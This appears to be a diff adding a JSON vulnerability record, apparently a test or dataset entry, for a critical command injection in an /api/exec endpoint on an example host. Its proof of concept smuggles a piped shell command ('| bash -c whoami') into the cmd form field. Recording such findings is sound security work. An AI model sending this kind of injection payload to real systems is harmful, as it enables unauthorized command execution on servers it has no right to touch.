@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0016",
+  "vuln_type": "rce",
+  "cwe": "CWE-78",
+  "title": "命令拼接接口管道注入",
+  "severity": "critical",
+  "target": {"scheme": "http", "host": "ops.example.com", "port": 8080},
+  "poc": {
+    "method": "POST",
+    "uri": "http://ops.example.com:8080/api/exec",
+    "headers": {
+      "User-Agent": "curl/8.0.1",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "http://ops.example.com:8080/"
+    },
+    "query": {},
+    "body": "cmd=| bash -c whoami",
+    "client_ip": "198.51.100.88"
+  },
+  "description": "cmd 参数通过管道拼接执行系统命令"
+}
